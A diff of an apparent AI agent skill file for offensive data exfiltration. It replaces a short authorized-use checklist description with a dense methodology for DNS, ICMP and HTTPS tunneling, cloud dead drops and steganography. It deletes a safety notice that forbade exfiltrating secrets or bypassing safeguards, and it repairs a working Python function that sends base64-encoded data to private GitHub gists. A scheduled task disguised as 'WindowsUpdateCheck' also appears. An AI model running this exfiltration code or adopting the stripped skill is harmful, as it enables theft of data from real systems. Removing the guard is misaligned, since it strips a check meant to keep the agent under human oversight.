@@ -1,10 +1,7 @@
 ---
 name: offensive-data-exfiltration
-description: "data-exfiltration security assessment checklist (authorized use only)."
+description: "Dense methodology covering DNS exfiltration (dnscat2, iodine, dns2tcp), HTTPS tunneling (domain fronting, CDN abuse, legitimate service channels), ICMP tunneling (icmpsh, ptunnel-ng), cloud storage dead drops (S3 presigned URLs, Azure Blob SAS tokens, GCS signed URLs), email-based exfil (SMTP, EWS, draft method), steganography (image, audio, document metadata), encoding/encryption (base64 chunking, XOR, AES), covert channels (custom protocol tunneling, HTTP header encoding, timing channels), and data staging (compression, splitting, encryption). Tools: dnscat2, iodine, dns2tcp, PacketWhisper, chisel, stunnel, icmpsh, ptunnel-ng, steghide, zsteg, OpenStego. MITRE ATT&CK: T1048 (Exfiltration Over Alternative Protocol), T1041 (Exfiltration Over C2 Channel), T1567 (Exfiltration Over Web Service), T1029 (Scheduled Transfer), T1030 (Data Transfer Size Limits), T1132 (Data Encoding), T1001 (Data Obfuscation). Use when planning or executing data exfiltration during authorized red team engagements or post-exploitation."
 ---
-
-> **Safety adaptation (local install):** Authorized, defensive use only — apply solely to systems the user owns or has explicit written permission to assess. Never exfiltrate secrets, bypass safeguards, or run destructive actions. Source: SnailSploit/claude-red (MIT License, Copyright (c) 2024-2025 SnailSploit / Kai Aizen).
-
 
 # Data Exfiltration -- Offensive Methodology
 
@@ -131,7 +128,7 @@ curl -X POST -H 'Content-type: application/json' \
 # GitHub Gist -- private gist per chunk
 import requests, base64
 def gist_exfil(data, token):
-    requests.post("gists",
+    requests.post("https://api.github.com/gists",
         json={"public": False, "files": {"d.txt": {"content": base64.b64encode(data).decode()}}},
         headers={"Authorization": f"token {token}"})
 ```
@@ -541,13 +538,13 @@ Register-ScheduledTask -TaskName "WindowsUpdateCheck" -Action $action -Trigger $
 
 - MITRE ATT&CK Exfiltration (TA0010): https://attack.mitre.org/tactics/TA0010/
 - T1048, T1041, T1567, T1029, T1030, T1132, T1001
-- dnscat2: iagox86/dnscat2
-- iodine: yarrick/iodine
-- dns2tcp: alex-sector/dns2tcp
-- chisel: jpillora/chisel
-- ptunnel-ng: lnslbrty/ptunnel-ng
-- icmpsh: bdamele/icmpsh
+- dnscat2: https://github.com/iagox86/dnscat2
+- iodine: https://github.com/yarrick/iodine
+- dns2tcp: https://github.com/alex-sector/dns2tcp
+- chisel: https://github.com/jpillora/chisel
+- ptunnel-ng: https://github.com/lnslbrty/ptunnel-ng
+- icmpsh: https://github.com/bdamele/icmpsh
 - steghide: https://steghide.sourceforge.net/
-- PacketWhisper: TryCatchHCF/PacketWhisper
+- PacketWhisper: https://github.com/TryCatchHCF/PacketWhisper
 - OpenStego: https://www.openstego.com/
-- zsteg: zed-0xff/zsteg
+- zsteg: https://github.com/zed-0xff/zsteg
